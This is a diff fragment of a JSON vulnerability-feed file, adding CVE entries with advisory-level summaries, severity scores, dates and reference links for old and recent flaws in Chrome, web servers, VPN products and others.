+      "cwe": null,
+      "references": [
+        "http://secunia.com/advisories/10736/",
+        "http://www.kb.cert.org/vuls/id/106324",
+        "http://www.security-express.com/archives/bugtraq/2004-01/0300.html",
+        "http://www.securityfocus.com/archive/1/351379",
+        "http://www.securityfocus.com/bid/9510"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-22063",
+      "summary": "The private keys of eight eMudhra intermediate CA certificates have been compromised. eMudhra revoked the eight affected intermediate certificates on October 18, 2026. While this is not a software vulnerability, CVE-2026-22063 has been assigned to track relevant changes in impacted NetApp products.",
+      "cvssScore": null,
+      "severity": "Medium",
+      "published": "2026-10-28",
+      "modified": "2026-10-28",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-22063",
+        "https://security.netapp.com/advisory/NTAP-20261027-0001"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-118344",
+      "summary": "Use after free in Layout in Google Chrome prior to 156.0.8078.73 allowed a remote attacker to execute arbitrary code inside the sandbox via a crafted HTML page. (Chromium security severity: Critical)",
+      "cvssScore": null,
+      "severity": "Unknown",
+      "published": "2026-10-28",
+      "modified": "2026-10-28",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-118344",
+        "https://chromereleases.googleblog.com/2026/10/stable-channel-update-for-desktop_0562499947.html",
+        "https://issues.chromium.org/issues/574852698"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-118348",
+      "summary": "Improper input validation in Skia in Google Chrome prior to 156.0.8078.73 allowed a remote attacker to potentially execute arbitrary code inside the sandbox via a crafted HTML page. (Chromium security severity: Critical)",
+      "cvssScore": null,
+      "severity": "Unknown",
+      "published": "2026-10-28",
+      "modified": "2026-10-28",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-118348",
+        "https://chromereleases.googleblog.com/2026/10/stable-channel-update-for-desktop_0562499947.html",
+        "https://issues.chromium.org/issues/574776938"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-0087",
+      "summary": "itetris/xitetris 1.6.2 and earlier trusts the PATH environmental variable to find and execute the gunzip program, which allows local users to gain root privileges by changing their PATH so that it points to a malicious gunzip program.",
+      "cvssScore": 7.2,
+      "severity": "High",
+      "published": "2001-02-12",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2000-12/0295.html",
+        "http://www.securityfocus.com/bid/2139",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5795",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-12/0295.html",
+        "http://www.securityfocus.com/bid/2139"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-0093",
+      "summary": "Vulnerability in telnetd in FreeBSD 1.5 allows local users to gain root privileges by modifying critical environmental variables that affect the behavior of telnetd.",
+      "cvssScore": 7.2,
+      "severity": "High",
+      "published": "2001-02-12",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "ftp://ftp.NetBSD.ORG/pub/NetBSD/misc/security/advisories/NetBSD-SA2000-017.txt.asc",
+        "ftp://ftp.NetBSD.ORG/pub/NetBSD/misc/security/advisories/NetBSD-SA2000-017.txt.asc"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-0699",
+      "summary": "Heap-based buffer overflow in ASN.1 decoding library in Check Point VPN-1 products, when Aggressive Mode IKE is implemented, allows remote attackers to execute arbitrary code by initiating an IKE negotiation and then sending an IKE packet with malformed ASN.1 data.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2004-09-28",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://secunia.com/advisories/12177/",
+        "http://securitytracker.com/alerts/2004/Jul/1010799.html",
+        "http://www.checkpoint.com/techsupport/alerts/asn1.html",
+        "http://www.ciac.org/ciac/bulletins/o-190.shtml",
+        "http://www.kb.cert.org/vuls/id/435358"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-1440",
+      "summary": "The Gateway GS-400 server has a default root password of \"0001n\" that can not be changed via the administrative interface, which can allow attackers to gain root privileges.",
+      "cvssScore": 10,
+      "severity": "Critical",
+      "published": "2003-04-11",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2002-08/0126.html",
+        "http://www.iss.net/security_center/static/9864.php",
+        "http://www.securityfocus.com/bid/5472",
+        "http://archives.neohapsis.com/archives/bugtraq/2002-08/0126.html",
+        "http://www.iss.net/security_center/static/9864.php"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-1441",
+      "summary": "Multiple buffer overflows in Tomahawk SteelArrow before 4.5 allow remote attackers to execute arbitrary code via (1) the Steelarrow Service (Steelarrow.exe) using a long UserIdent Cookie header, (2) DLLHOST.EXE (Steelarrow.dll) via a request for a long .aro file, or (3) DLLHOST.EXE via a Chunked Transfer-Encoding request.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2003-04-11",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/vulnwatch/2002-q3/0085.html",
+        "http://online.securityfocus.com/archive/1/288013",
+        "http://www.iss.net/security_center/static/9888.php",
+        "http://www.iss.net/security_center/static/9889.php",
+        "http://www.iss.net/security_center/static/9890.php"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0773",
+      "summary": "Bajie HTTP web server 0.30a allows remote attackers to read arbitrary files via a URL that contains a \"....\", a variant of the dot dot directory traversal attack.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2000-10-20",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2000-07/0426.html",
+        "http://www.securityfocus.com/bid/1522",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5021",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-07/0426.html",
+        "http://www.securityfocus.com/bid/1522"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0774",
+      "summary": "The sample Java servlet \"test\" in Bajie HTTP web server 0.30a reveals the real pathname of the web document root.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2000-10-20",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2000-07/0426.html",
+        "http://www.securityfocus.com/bid/1521",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-07/0426.html",
+        "http://www.securityfocus.com/bid/1521"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-0261",
+      "summary": "Directory traversal vulnerability in InstantServers MiniPortal 1.1.5 and earlier allows remote authenticated users to read arbitrary files via a ... (modified dot dot) in the GET command.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2002-05-29",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=101329397901071&w=2",
+        "http://www.instantservers.com/releases.html",
+        "http://www.iss.net/security_center/static/8171.php",
+        "http://www.securityfocus.com/bid/4075",
+        "http://marc.info/?l=bugtraq&m=101329397901071&w=2"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-0262",
+      "summary": "Directory traversal vulnerability in netget for Sybex E-Trainer web server allows remote attackers to read arbitrary files via a .. (dot dot) in the file parameter.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2002-05-29",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=101344812311216&w=2",
+        "http://www.iss.net/security_center/static/8175.php",
+        "http://www.securityfocus.com/bid/4071",
+        "http://marc.info/?l=bugtraq&m=101344812311216&w=2",
+        "http://www.iss.net/security_center/static/8175.php"
       ],
       "vulnerableProducts": [],
       "isExploited": false
